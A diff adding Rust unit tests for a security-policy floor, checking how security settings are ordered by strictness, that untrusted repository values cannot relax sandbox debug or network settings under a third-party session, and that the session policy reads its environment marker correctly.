+    /// A shape mismatch must not answer "stricter". A `Bool` compared against a
+    /// `Text` is not comparable, and a comparison that cannot be made returning
+    /// `true` would let a wrongly-typed repo value clamp a real one away.
+    #[test]
+    fn t_is_stricter_refuses_to_order_mismatched_shapes() {
+        let key = SecurityCriticalKey::SandboxDebug;
+        assert!(!is_stricter(
+            key,
+            &SecurityValue::Bool(false),
+            &SecurityValue::text("true")
+        ));
+        assert!(!is_stricter(
+            key,
+            &SecurityValue::text("false"),
+            &SecurityValue::Bool(true)
+        ));
+        // The positive control: the same key with both shapes correct DOES order.
+        assert!(is_stricter(
+            key,
+            &SecurityValue::Bool(false),
+            &SecurityValue::Bool(true)
+        ));
+        assert!(!is_stricter(
+            key,
+            &SecurityValue::Bool(true),
+            &SecurityValue::Bool(false)
+        ));
+
+        // An off-ladder spelling is unordered in both directions, so a typo
+        // neither clamps nor is clamped.
+        let mode = SecurityCriticalKey::SecretShieldingMode;
+        assert!(!is_stricter(
+            mode,
+            &SecurityValue::text("STRICT"),
+            &SecurityValue::text("off")
+        ));
+        assert!(!is_stricter(
+            mode,
+            &SecurityValue::text("off"),
+            &SecurityValue::text("STRICT")
+        ));
+        // Positive control on the same ladder, exact spellings.
+        assert!(is_stricter(
+            mode,
+            &SecurityValue::text("strict"),
+            &SecurityValue::text("off")
+        ));
+
+        // A PROPER PREFIX of a rung is off-ladder, in both positions. Census row
+        // PF35 degraded `rung_index`'s `*rung == value` to
+        // `rung.starts_with(value)` and SURVIVED: the four shapes for an identity
+        // comparison were applied to the versioned profile name and never to the
+        // ladder's own rung lookup, so no fixture used a prefix of a rung as a
+        // value. Under that mutation `"of"` resolves to the `off` rung and
+        // `"stric"` to `strict`, which silently orders two spellings the engine
+        // does not know.
+        for (candidate, reference) in [
+            ("stric", "off"),
+            ("of", "strict"),
+            ("o", "strict"),
+            ("s", "off"),
+        ] {
+            assert!(
+                !is_stricter(
+                    mode,
+                    &SecurityValue::text(candidate),
+                    &SecurityValue::text(reference)
+                ),
+                "{candidate:?} is a prefix of a rung, not a rung"
+            );
+            assert!(
+                !is_stricter(
+                    mode,
+                    &SecurityValue::text(reference),
+                    &SecurityValue::text(candidate)
+                ),
+                "{candidate:?} must be unordered in the other direction too"
+            );
+        }
+    }
+
+    /// `apply_policy_floor` reports every key it was given, in order, and
+    /// `into_result` fails on the first refusal without producing an effective
+    /// value for it.
+    #[test]
+    fn t_report_preserves_order_and_fails_on_the_first_refusal() {
+        let requests = vec![
+            KeyRequest::single(
+                SecurityCriticalKey::SecretShieldingPatterns,
+                configured("user"),
+                SecurityValue::Bool(true),
+            ),
+            KeyRequest::single(
+                SecurityCriticalKey::SandboxDebug,
+                untrusted("repo"),
+                SecurityValue::Bool(true),
+            ),
+            KeyRequest::single(
+                SecurityCriticalKey::SandboxAllowNetwork,
+                untrusted("repo"),
+                SecurityValue::Bool(true),
+            ),
+        ];
+        let report = apply_policy_floor(&requests, SessionPolicy::THIRD_PARTY);
+        assert_eq!(report.rows.len(), 3);
+        assert_eq!(
+            report.rows[0].key,
+            SecurityCriticalKey::SecretShieldingPatterns
+        );
+        assert_eq!(report.rows[1].key, SecurityCriticalKey::SandboxDebug);
+        assert_eq!(report.rows[2].key, SecurityCriticalKey::SandboxAllowNetwork);
+        assert_eq!(report.refusals().len(), 2);
+        let first = report.into_result().expect_err("must refuse");
+        assert_eq!(first.kind, FloorRefusalKind::ThirdPartyDebugForbidden);
+
+        // The positive control: the same three requests with the two relaxations
+        // flipped to their safe values pass.
+        let safe = vec![
+            KeyRequest::single(
+                SecurityCriticalKey::SecretShieldingPatterns,
+                configured("user"),
+                SecurityValue::Bool(true),
+            ),
+            KeyRequest::single(
+                SecurityCriticalKey::SandboxDebug,
+                untrusted("repo"),
+                SecurityValue::Bool(false),
+            ),
+            KeyRequest::single(
+                SecurityCriticalKey::SandboxAllowNetwork,
+                untrusted("repo"),
+                SecurityValue::Bool(false),
+            ),
+        ];
+        let report = apply_policy_floor(&safe, SessionPolicy::THIRD_PARTY);
+        assert!(report.into_result().is_ok());
+        assert!(report.refusals().is_empty());
+    }
+
+    /// The env-reading step has its own assertion, in both directions.
+    ///
+    /// M16 census rows ST12 and LP02b both survived because every test classified
+    /// an already-read value and nothing read the source. `SessionPolicy::from_env`
+    /// is the one step no caller can substitute for, and it is what lets
+    /// `rest_branch_cmd` stop reading the marker itself.
+    #[test]
+    fn t_session_policy_actually_reads_the_environment() {
+        const MARKER: &str = crate::session_trust::THIRD_PARTY_GRANT_ENV;
+        struct Guard(Option<String>);
+        impl Drop for Guard {
+            fn drop(&mut self) {
+                match &self.0 {
+                    Some(v) => unsafe { std::env::set_var(MARKER, v) },
+                    None => unsafe { std::env::remove_var(MARKER) },
+                }
+            }
+        }
+        let _restore = Guard(std::env::var(MARKER).ok());
+
+        unsafe { std::env::remove_var(MARKER) };
+        assert_eq!(SessionPolicy::from_env(), SessionPolicy::UNRESTRICTED);
+
+        for present in ["1", "true", "yes", "on", "grant-7"] {
+            unsafe { std::env::set_var(MARKER, present) };
+            assert_eq!(
+                SessionPolicy::from_env(),
+                SessionPolicy::THIRD_PARTY,
+                "{present:?} must read as a grant in force"
+            );
+        }
+        for absent in ["", "0", "false", "no", " OFF "] {
+            unsafe { std::env::set_var(MARKER, absent) };
+            assert_eq!(
+                SessionPolicy::from_env(),
+                SessionPolicy::UNRESTRICTED,
+                "{absent:?} must read as no grant"
+            );
+        }
+    }
+}
